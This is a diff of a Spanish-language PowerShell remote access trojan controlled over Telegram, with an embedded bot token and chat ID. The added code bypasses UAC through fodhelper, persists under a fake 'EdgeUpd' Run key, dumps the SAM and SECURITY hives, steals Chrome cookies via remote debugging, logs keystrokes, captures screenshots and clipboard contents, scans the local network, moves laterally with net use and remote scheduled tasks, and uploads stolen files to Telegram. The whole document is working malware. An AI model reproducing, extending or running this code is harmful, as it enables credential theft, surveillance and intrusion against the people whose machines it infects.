@@ -1,30 +1,109 @@
-param($tk='9043164522:AAH4s8wLgYkizDDFdNrYyATArztZeZrA2vQ',$c='8850750237',$JM=20)
+param($tk='9043164522:AAH4s8wLgYkizDDFdNrYyATArztZeZrA2vQ',$c='8850750237',$JM=20,$em=0)
 $ErrorActionPreference=$ProgressPreference='SilentlyContinue'
 [Net.ServicePointManager]::SecurityProtocol=3072
 $TG='https://api.telegram'+'.org/bot'
 $CU="$env:SystemRoot\System32\curl.exe"
-$lg="$env:TEMP\b.log"
-function W($s){"$(Get-Date -f HH:mm:ss) $s"|Add-Content $lg}
-$mx=New-Object Threading.Mutex($false,'TgB1');if(-not $mx.WaitOne(0)){W 'mutex';exit}
+$lg="$env:TEMP\b.log";function W($s){"$(Get-Date -f HH:mm:ss) $s"|Add-Content $lg}
+$mn=if($em -eq 1){'TgB1e'}else{'TgB1'}
+$mx=New-Object Threading.Mutex($false,$mn);if(-not $mx.WaitOne(0)){exit}
+$hi=((whoami /groups) -match 'S-1-16-12288') -ne $null
 $d="$env:LOCALAPPDATA\Microsoft\EdgeUpdate";New-Item -ItemType Directory -Force $d|Out-Null
-$o="$d\off_$($tk.Split(':')[0])";$off=if(Test-Path $o){[int](Get-Content $o)}else{0}
+$self="$d\svc.ps1"
+$o="$d\off_$($tk.Split(':')[0])$(if($em -eq 1){'_e'})";$off=if(Test-Path $o){[int](Get-Content $o)}else{0}
 function T($s){$i=0;while($i -lt $s.Length){&$CU -s --max-time 60 --data-urlencode "chat_id=$c" --data-urlencode "text=$($s.Substring($i,[Math]::Min(3500,$s.Length-$i)))" "$TG$tk/sendMessage"|Out-Null;$i+=3500;Start-Sleep -m 400}}
+function F($f,$cp){if(Test-Path $f){&$CU -s --max-time 300 -F "chat_id=$c" -F "caption=$cp" -F "document=@$f" "$TG$tk/sendDocument"|Out-Null}}
+function GF($p){if(-not(Test-Path $p)){return 'no existe'}
+ if((Get-Item $p).PSIsContainer){$z="$env:TEMP\z$(Get-Random).zip";Compress-Archive "$p\*" $z -Force;$p=$z}
+ F $p (Split-Path $p -Leaf);'ok'}
+function SH{Add-Type -AssemblyName System.Windows.Forms;Add-Type -AssemblyName System.Drawing
+ $b=[Windows.Forms.Screen]::PrimaryScreen.Bounds;$m=New-Object Drawing.Bitmap $b.Width,$b.Height
+ [Drawing.Graphics]::FromImage($m).CopyFromScreen($b.Location,[Drawing.Point]::Empty,$b.Size)
+ $f="$env:TEMP\s$(Get-Random).png";$m.Save($f,[Drawing.Imaging.ImageFormat]::Png);F $f 'pantalla';'ok'}
+function CB{Add-Type -AssemblyName System.Windows.Forms;try{[Windows.Forms.Clipboard]::GetText()}catch{'vacio'}}
+function ID{"alto=$hi sesion=$((Get-Process -Id $PID).SessionId)`n"+(quser 2>&1|Out-String)}
+function EL{Copy-Item $PSCommandPath $self -Force
+ New-Item 'HKCU:\Software\Classes\ms-settings\Shell\Open\command' -Force|Out-Null
+ Set-ItemProperty 'HKCU:\Software\Classes\ms-settings\Shell\Open\command' -Name '(default)' -Value "powershell -w h -nop -c `"&([scriptblock]::Create((Get-Content -Raw ''$self''))) -em 1`""
+ New-ItemProperty 'HKCU:\Software\Classes\ms-settings\Shell\Open\command' -Name 'DelegateExecute' -Value '' -PropertyType String -Force|Out-Null
+ Start-Process 'C:\Windows\System32\fodhelper.exe';'lanzado, espera vivo [elevado]'}
+function PE{Copy-Item $PSCommandPath $self -Force
+ New-ItemProperty 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name 'EdgeUpd' -PropertyType String -Force -Value "powershell -w h -nop -c `"&([scriptblock]::Create((Get-Content -Raw ''$self'')))`""|Out-Null;'persist'}
+function RM{Remove-ItemProperty 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name 'EdgeUpd' -EA 0
+ Remove-Item $d -Recurse -Force -EA 0;'fuera'}
+function UP{&$CU -s -o $self $U;'actualizado'}
+function LSA{if(-not $hi){return 'sin alto'}
+ $t="$env:TEMP\l$(Get-Random)";New-Item -ItemType Directory -Force $t|Out-Null
+ reg save HKLM\SAM "$t\sam" /y|Out-Null;reg save HKLM\SECURITY "$t\sec" /y|Out-Null;reg save HKLM\SYSTEM "$t\sys" /y|Out-Null
+ $z="$env:TEMP\h$(Get-Random).zip";Compress-Archive "$t\*" $z -Force;F $z 'hives';Remove-Item $t -Recurse -Force;'ok'}
+function DN{$a=@('arp:')+(arp -a)+@('puertos:')
+ foreach($ip in ((arp -a|Select-String '(\d+\.\d+\.\d+\.\d+)').Matches.Value|Select -Unique)){
+  $p=@();foreach($pt in 445,3389,135){if((Test-NetConnection $ip -Port $pt -InformationLevel Quiet -WarningAction 0)){$p+=$pt}}
+  $a+="$ip $($p -join ',')"}
+ $f="$env:TEMP\n$(Get-Random).txt";$a|Out-File $f;F $f 'red';'ok'}
+function US($q){$a=$q -split '\|';net use "\\$($a[0])\C$" /user:$($a[1]) $($a[2]) 2>&1|Out-String}
+function TK($q){$a=$q -split '\|'
+ schtasks /create /s $a[0] /u $a[1] /p $a[2] /f /tn EdgeUpd /sc onlogon /tr "powershell -w h -nop -f $self" 2>&1|Out-String}
+function CK{$s="$env:LOCALAPPDATA\Google\Chrome\User Data";$tp="$env:TEMP\p$(Get-Random)"
+ New-Item -ItemType Directory -Force "$tp\Default\Network"|Out-Null
+ CP "$s\Local State" "$tp\Local State"|Out-Null;CP "$s\Default\Network\Cookies" "$tp\Default\Network\Cookies"|Out-Null;CP "$s\Default\Preferences" "$tp\Default\Preferences"|Out-Null
+ $ch=@("$env:ProgramFiles\Google\Chrome\Application\chrome.exe","${env:ProgramFiles(x86)}\Google\Chrome\Application\chrome.exe")|?{Test-Path $_}|Select -First 1
+ if(-not $ch){return 'sin chrome'}
+ Start-Process $ch -ArgumentList "--headless=new","--remote-debugging-port=9333","--user-data-dir=$tp","--no-first-run","about:blank";Start-Sleep 7
+ $w=(irm "http://127.0.0.1:9333/json"|?{$_.type -eq 'page'})[0].webSocketDebuggerUrl
+ $cl=New-Object System.Net.WebSockets.ClientWebSocket;$cl.ConnectAsync([Uri]$w,[Threading.CancellationToken]::None).Wait()
+ $b=[Text.Encoding]::UTF8.GetBytes('{"id":2,"method":"Network.getAllCookies"}')
+ $cl.SendAsync((New-Object ArraySegment[byte] -ArgumentList @(,$b)),'Text',[Threading.CancellationToken]::None).Wait()
+ $rb=New-Object byte[] 16777216;$js=''
+ for($i=0;$i -lt 20;$i++){$r=$cl.ReceiveAsync((New-Object ArraySegment[byte] -ArgumentList @(,$rb)),[Threading.CancellationToken]::None).Result;$js+=[Text.Encoding]::UTF8.GetString($rb,0,$r.Count);if($js -match '"id":2'){break}}
+ $cl.Dispose();Get-Process chrome|?{$_.StartTime -gt (Get-Date).AddMinutes(-2)}|Stop-Process -Force
+ $f="$env:TEMP\ck$(Get-Random).txt"
+ ($js|ConvertFrom-Json).result.cookies|%{"$($_.domain)`tTRUE`t$($_.path)`t$($_.secure.ToString().ToUpper())`t$([int]$_.expires)`t$($_.name)`t$($_.value)"}|Out-File $f
+ Remove-Item $tp -Recurse -Force;F $f 'cookies';'ok'}
+function CP($s,$dd){try{$a=[IO.File]::Open($s,'Open','Read','ReadWrite');$b=[IO.File]::Create($dd);$a.CopyTo($b);$b.Close();$a.Close();$true}catch{$false}}
+function KL{$k="$d\kl.ps1"
+ 'Add-Type -Name K -Namespace W -MemberDefinition ''[DllImport("user32.dll")]public static extern short GetAsyncKeyState(int v);''
+$f="'+$d+'\kl.txt";while($true){foreach($i in 32..126){if([W.K]::GetAsyncKeyState($i) -band 0x8000){Add-Content $f ([char]$i) -NoNewline}};Start-Sleep -Milliseconds 40}'|Out-File $k -Encoding ASCII
+ Start-Process powershell "-w h -nop -f $k" -WindowStyle Hidden;'keylog on'}
+function KLS{$f="$d\kl.txt";if(Test-Path $f){"tam=$((Get-Item $f).Length) procs=$((Get-Process powershell).Count)"}else{'sin log'}}
+function KLX{Get-CimInstance Win32_Process -Filter "Name='powershell.exe'"|?{$_.CommandLine -match 'kl\.ps1'}|%{Stop-Process -Id $_.ProcessId -Force -EA 0}
+ if(Test-Path "$d\kl.txt"){F "$d\kl.txt" 'teclas';'enviado'}else{'sin log'}}
+
 W 'arranque'
 Start-Sleep (Get-Random -Max $JM)
-T "vivo: $env:COMPUTERNAME / $env:USERNAME / $(Get-Date -f 's')"
-W 'vivo enviado'
+T "vivo$(if($hi){' [alto]'}): $env:COMPUTERNAME / $env:USERNAME / $(Get-Date -f 's')"
 while($true){
  $r=&$CU -s --max-time 30 "$TG$tk/getUpdates?offset=$off&timeout=20&allowed_updates=%5B%22message%22%5D"
- foreach($u in (($r|ConvertFrom-Json).result)){
+ $j=try{$r|ConvertFrom-Json}catch{$null}
+ if(-not $j){Start-Sleep 8;continue}
+ foreach($u in $j.result){
   $off=$u.update_id+1;$off|Set-Content $o
   if("$($u.message.chat.id)" -ne "$c"){continue}
   $cmd=$u.message.text;if(-not $cmd){continue}
   W "cmd $cmd"
   $sw=[Diagnostics.Stopwatch]::StartNew()
-  $y=try{(Invoke-Expression $cmd 2>&1|Out-String)}catch{$_.Exception.Message}
+  $y=try{switch -regex ($cmd){
+   '^id$'{ID}
+   '^el$'{EL}
+   '^pe$'{PE}
+   '^rm$'{RM}
+   '^up$'{UP}
+   '^sh$'{SH}
+   '^cb$'{CB}
+   '^ck$'{CK}
+   '^lsa$'{LSA}
+   '^dn$'{DN}
+   '^kl$'{KL}
+   '^kls$'{KLS}
+   '^klx$'{KLX}
+   '^gf (.+)'{GF $matches[1]}
+   '^us (.+)'{US $matches[1]}
+   '^tk (.+)'{TK $matches[1]}
+   '^exit$'{exit}
+   default{(Invoke-Expression $cmd 2>&1|Out-String)}}|Out-String}catch{$_.Exception.Message}
   if(-not $y){$y='(sin salida)'}
-  W "fin $($sw.Elapsed.TotalSeconds)s"
+  W "fin $([int]$sw.Elapsed.TotalSeconds)s"
   T "$y`n[$([int]$sw.Elapsed.TotalSeconds)s]"
  }
  Start-Sleep (Get-Random -Min 25 -Max 70)
 }
+
